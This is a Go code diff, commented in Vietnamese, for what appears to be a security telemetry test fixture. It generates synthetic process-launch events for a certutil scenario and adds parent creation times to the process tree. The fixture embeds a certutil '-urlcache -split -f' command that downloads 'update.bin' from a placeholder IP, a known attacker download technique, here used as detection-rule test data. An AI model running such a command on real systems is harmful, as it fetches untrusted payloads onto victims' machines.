@@ -27,10 +27,11 @@ const certutilAttempts = 3
 // Trả ba bản ghi theo thứ tự thời gian; lỗi khi mã hoá lỗi.
 func CertutilRecords() ([][]byte, error) {
 	items := make([][]byte, 0, certutilAttempts)
+	cmdBorn := certutilBorn(certutilParents[len(certutilParents)-1]) // cmd.exe cuối chuỗi chạy certutil.
 	for n := range certutilAttempts {
 		at := kt05Epoch.Add(time.Duration(n*5) * time.Second).UnixMilli()
 		// Mỗi lần chạy một tiến trình riêng, cùng một cửa sổ cmd.exe (PID 4000).
-		item, err := certutilLaunch(at, uint32(4100+n*4), 4000, `C:\Windows\System32\certutil.exe`, // #nosec G115 -- ba giá trị nhỏ.
+		item, err := certutilLaunch(at, uint32(4100+n*4), 4000, cmdBorn, `C:\Windows\System32\certutil.exe`, // #nosec G115 -- ba giá trị nhỏ.
 			`certutil.exe -urlcache -split -f http://192.0.2.77/update.bin C:\Users\Public\update.bin`)
 		if err != nil {
 			return nil, err
@@ -59,25 +60,34 @@ var certutilParents = []certutilParent{
 	{before: 30 * time.Second, pid: 4000, parentPid: 3688, image: `C:\Windows\System32\cmd.exe`, cmdLine: `C:\Windows\System32\cmd.exe`},
 }
 
+// certutilBorn là giờ tạo (mili giây UTC) của một tiến trình trong chuỗi cha, cũng là giờ phát
+// sinh của sự kiện khởi chạy nó.
+func certutilBorn(parent certutilParent) int64 {
+	return kt05Epoch.Add(-parent.before).UnixMilli()
+}
+
 // CertutilParentRecords sinh sự kiện khởi chạy của chuỗi cha quanh certutil (LLD 9.9 mục 9),
 // theo thứ tự cha trước con, cùng khuôn và cùng giờ cố định như CertutilRecords.
 //
 // Trả ba bản ghi; lỗi khi mã hoá lỗi.
 func CertutilParentRecords() ([][]byte, error) {
 	items := make([][]byte, 0, len(certutilParents))
+	parentBorn := int64(0) // Cha của explorer.exe không được gửi: không biết giờ tạo của nó.
 	for _, parent := range certutilParents {
-		at := kt05Epoch.Add(-parent.before).UnixMilli()
-		item, err := certutilLaunch(at, parent.pid, parent.parentPid, parent.image, parent.cmdLine)
+		at := certutilBorn(parent)
+		item, err := certutilLaunch(at, parent.pid, parent.parentPid, parentBorn, parent.image, parent.cmdLine)
 		if err != nil {
 			return nil, err
 		}
 		items = append(items, item)
+		parentBorn = at
 	}
 	return items, nil
 }
 
-// certutilLaunch mã hoá một sự kiện khởi chạy tiến trình của kịch bản certutil.
-func certutilLaunch(at int64, pid, parentPid uint32, image, cmdLine string) ([]byte, error) {
+// certutilLaunch mã hoá một sự kiện khởi chạy tiến trình của kịch bản certutil. at là giờ phát
+// sinh và giờ tạo; parentBorn là giờ tạo của tiến trình cha, 0 khi không biết.
+func certutilLaunch(at int64, pid, parentPid uint32, parentBorn int64, image, cmdLine string) ([]byte, error) {
 	item, err := proto.MarshalOptions{Deterministic: true}.Marshal(&uplinkv1.TelemetryItemV1{
 		EventTimeUnixMs: at,
 		Body: &uplinkv1.TelemetryItemV1_Process{Process: &uplinkv1.ProcessActivityV1{
@@ -85,9 +95,11 @@ func certutilLaunch(at int64, pid, parentPid uint32, image, cmdLine string) ([]b
 			Pid:               pid,                                         // PID của tiến trình này.
 			ParentPid:         parentPid,                                   // Nối cây tiến trình: PID của tiến trình đã tạo ra nó.
 			CreatedTimeUnixMs: at,                                          // Phân biệt hai tiến trình dùng chung một PID.
-			Image:             &uplinkv1.FileObservationV1{Path: image},    // Tệp chạy.
-			CmdLine:           cmdLine,                                     // Dòng lệnh mà luật so.
-			Account:           `KT05\ketoan01`,                             // Người dùng đang đăng nhập.
+			// Giờ tạo của cha: cây nối đúng cha kể cả khi PID của cha đã được dùng lại.
+			ParentCreatedTimeUnixMs: parentBorn,
+			Image:                   &uplinkv1.FileObservationV1{Path: image}, // Tệp chạy.
+			CmdLine:                 cmdLine,                                  // Dòng lệnh mà luật so.
+			Account:                 `KT05\ketoan01`,                          // Người dùng đang đăng nhập.
 		}},
 	})
 	if err != nil {
